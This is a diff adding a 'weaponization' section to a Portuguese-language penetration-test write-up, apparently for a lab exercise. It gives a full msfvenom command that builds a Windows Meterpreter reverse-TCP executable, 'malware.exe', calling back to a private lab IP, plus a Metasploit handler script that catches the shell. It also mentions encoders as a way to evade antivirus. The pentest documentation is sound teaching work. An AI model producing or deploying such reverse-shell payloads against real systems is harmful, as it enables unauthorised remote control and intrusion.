@@ -68,3 +68,41 @@ Um encoder modifica o binário do script do Payload para fazer o by-pass do anti
 
 # ARMAMENTO
 
+Após identificar as vulnerabilidades, nessa fase vamos realizar os exploits das vulnerabilidades reconhecidas.
+
+O `msfvenom` gera um payload em vários formatos, como `.exe`, `.dll`, script etc.
+
+É importante utilizar encoder para evasão das defesas, porém não vamos fazer nesse pentest.
+Como não tem encoder, se for jogar em um VirusTotal, vai acusar.
+
+**Criado um reverse TCP com o Meterpreter utilizando o `msfvenom`, chamado `malware.exe`.**
+
+```bash
+msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.75.130 lport=666 -f exe -o /home/kali/attack/malware.exe
+```
+
+
+![Arm](evidence/a1.png)
+
+
+
+Criar um Resource Script com um payload do `Meterpreter`, permitindo iniciar o listener que vai ficar aguardando a conexão.
+
+Meterpreter é um payload do Metasploit que permite estabelecer uma sessão interativa com o sistema remoto.
+
+**Resource Script**
+
+```bash
+nano /usr/share/metasploit-framework/scripts/resource/eternal.rc
+```
+
+```text
+use exploit/multi/handler
+use payload/windows/meterpreter/reverse_tcp
+set LHOST 192.168.75.130
+set LPORT 666
+exploit
+```
+
+
+
